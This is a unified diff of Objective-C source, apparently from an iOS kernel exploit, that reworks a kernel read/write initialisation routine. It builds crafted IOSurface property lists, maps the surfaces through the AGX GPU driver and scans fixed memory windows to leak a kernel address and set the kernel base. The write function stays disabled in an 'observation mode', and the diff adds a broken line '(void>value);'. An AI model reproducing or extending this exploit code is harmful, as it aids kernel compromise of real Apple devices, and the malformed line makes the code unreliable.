@@ -82,9 +82,9 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-static NSArray<NSString *> *f1_xml_profiles(void) {
-    /* Profil[0]: 64x64 4-slice sıkıştırmasız plane */
-    NSString *p0 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+static NSString *build_p0_xml(int sliceCount, int bytesPerRow, int planeSize) {
+    return [NSString stringWithFormat:
+           @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
            "<plist version=\"1.0\"><dict>"
@@ -93,40 +93,15 @@ static NSArray<NSString *> *f1_xml_profiles(void) {
            "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
            "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
            "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
-           "<key>IOSurfaceSliceCount</key><integer>4</integer>"
+           "<key>IOSurfaceSliceCount</key><integer>%d</integer>"
            "<key>IOSurfacePlaneInfo</key><array><dict>"
            "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
            "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
            "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePlaneBytesPerRow</key><integer>256</integer>"
-           "<key>IOSurfacePlaneSize</key><integer>16384</integer>"
-           "</dict></array></dict></plist>\n";
-
-    /* Profil[1]: 128x128 (64 KB) tek düzlem yüzey */
-    NSString *p1 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-           "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-           "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-           "<plist version=\"1.0\"><dict>"
-           "<key>IOSurfaceWidth</key><integer>128</integer>"
-           "<key>IOSurfaceHeight</key><integer>128</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
-           "</dict></plist>\n";
-
-    /* Profil[2]: 256x256 (256 KB = 0x40000) geniş tahsisli yüzey */
-    NSString *p2 = @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-           "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-           "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-           "<plist version=\"1.0\"><dict>"
-           "<key>IOSurfaceWidth</key><integer>256</integer>"
-           "<key>IOSurfaceHeight</key><integer>256</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "<key>IOSurfaceAllocSize</key><integer>262144</integer>"
-           "</dict></plist>\n";
-
-    return @[p0, p1, p2];
+           "<key>IOSurfacePlaneBytesPerRow</key><integer>%d</integer>"
+           "<key>IOSurfacePlaneSize</key><integer>%d</integer>"
+           "</dict></array></dict></plist>\n",
+           sliceCount, bytesPerRow, planeSize];
 }
 
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
@@ -387,27 +362,40 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    NSArray<NSString *> *profiles = f1_xml_profiles();
+    typedef struct {
+        const char *label;
+        int slices;
+        int bpr;
+        int planeSz;
+    } p0_variant_t;
+
+    const p0_variant_t variants[] = {
+        { "P0_base",   4, 256, 16384 },
+        { "P0_slice2", 2, 256, 16384 },
+        { "P0_bpr512", 4, 512, 32768 },
+    };
+
     uint64_t observedKva = 0;
 
-    for (NSUInteger i = 0; i < profiles.count; i++) {
+    for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
+        NSString *xml = build_p0_xml(variants[i].slices, variants[i].bpr, variants[i].planeSz);
         kern_return_t pKr = KERN_SUCCESS;
-        uint32_t sid = create_surface(gConn, profiles[i], &pKr);
+        uint32_t sid = create_surface(gConn, xml, &pKr);
         if (sid == 0) {
-            observer_log(@"Profil[%lu] -> sid=0 kr=0x%x", (unsigned long)i, pKr);
+            observer_log(@"%s -> sid=0 kr=0x%x", variants[i].label, pKr);
             continue;
         }
 
         IOSurfaceRef surf = IOSurfaceLookup(sid);
         if (!surf) {
-            observer_log(@"Profil[%lu] sid=%u IOSurfaceLookup başarısız.", (unsigned long)i, sid);
+            observer_log(@"%s sid=%u IOSurfaceLookup başarısız.", variants[i].label, sid);
             continue;
         }
 
         void *base = IOSurfaceGetBaseAddress(surf);
         size_t alloc = IOSurfaceGetAllocSize(surf);
         if (!base || alloc < 0x10000) {
-            observer_log(@"Profil[%lu] sid=%u geçersiz base/alloc (%p / 0x%zx)", (unsigned long)i, sid, base, alloc);
+            observer_log(@"%s sid=%u geçersiz base/alloc (%p / 0x%zx)", variants[i].label, sid, base, alloc);
             CFRelease(surf);
             continue;
         }
@@ -417,7 +405,7 @@ int krw_init(void) {
                                                   options:MTLResourceStorageModeShared
                                               deallocator:nil];
         if (!buf) {
-            observer_log(@"Profil[%lu] sid=%u MTLBuffer oluşturulamadı.", (unsigned long)i, sid);
+            observer_log(@"%s sid=%u MTLBuffer oluşturulamadı.", variants[i].label, sid);
             CFRelease(surf);
             continue;
         }
@@ -426,35 +414,22 @@ int krw_init(void) {
         uint64_t span = 0;
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_single(sid, &ac, &span, &mapKr);
-        observer_log(@"Profil[%lu] sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
-                     (unsigned long)i, sid, alloc, ga, span, mapKr);
+        observer_log(@"%s sid=%u (sl=%d bpr=%d psz=%d) -> ga=0x%llx span=0x%llx mapKr=0x%x",
+                     variants[i].label, sid, variants[i].slices, variants[i].bpr, variants[i].planeSz,
+                     ga, span, mapKr);
 
         if (ga != 0 && ac != 0) {
-            char t18[32], t38[32], tMid[32];
-            snprintf(t18, sizeof(t18), "P%lu:win18k", (unsigned long)i);
-            snprintf(t38, sizeof(t38), "P%lu:win38k", (unsigned long)i);
-            snprintf(tMid, sizeof(tMid), "P%lu:mid18_38", (unsigned long)i);
+            char t18[32], t38[32], tTail[32];
+            snprintf(t18, sizeof(t18), "%s:win18k", variants[i].label);
+            snprintf(t38, sizeof(t38), "%s:win38k", variants[i].label);
+            snprintf(tTail, sizeof(tTail), "%s:tail38", variants[i].label);
 
+            /* 1) Bilinen kümelerin yakın planı */
             scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
             scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
-            /* Ara bölgeyi hızlı tarama (0x180c0..0x37fe0 step=0x400) */
-            scan_surface_window(buf, 0x18400, 0x37c00, 0x400, tMid, ga, 8, &observedKva);
+            /* 2) 0x38020 sonrasını 0x20 adımla tarama (0x38040..0x38400) */
+            scan_surface_window(buf, 0x38040, 0x38400, 0x20, tTail, ga, 12, &observedKva);
 
-            if (verify_kernel_va_range(observedKva)) {
-                if (gSurf) CFRelease(gSurf);
-                if (gAgxConn) IOServiceClose(gAgxConn);
-                gSurf = surf;
-                gF1Sid = sid;
-                gF1Buf = buf;
-                gAgxConn = ac;
-                gRawGpuVa = ga;
-                gAgxSpan = span;
-                gKernelBase = observedKva;
-                gAgxVa = observedKva;
-                return KRW_SUCCESS;
-            }
-
-            /* Henüz KVA yoksa son başarılı yüzeyi state olarak koru, öncekini serbest bırak */
             if (gSurf) CFRelease(gSurf);
             if (gAgxConn) IOServiceClose(gAgxConn);
             gSurf = surf;
@@ -464,6 +439,12 @@ int krw_init(void) {
             gRawGpuVa = ga;
             gAgxSpan = span;
             gAgxVa = ga;
+
+            if (verify_kernel_va_range(observedKva)) {
+                gKernelBase = observedKva;
+                gAgxVa = observedKva;
+                return KRW_SUCCESS;
+            }
         } else {
             if (ac) IOServiceClose(ac);
             CFRelease(surf);
@@ -509,7 +490,7 @@ uint32_t kread32(uint64_t kaddr) {
 
 bool kwrite32(uint64_t kaddr, uint32_t value) {
     (void)kaddr;
-    (void)value;
+    (void>value);
     observer_log(@"Gözlem modunda kwrite32 engellendi.");
     return false;
 }
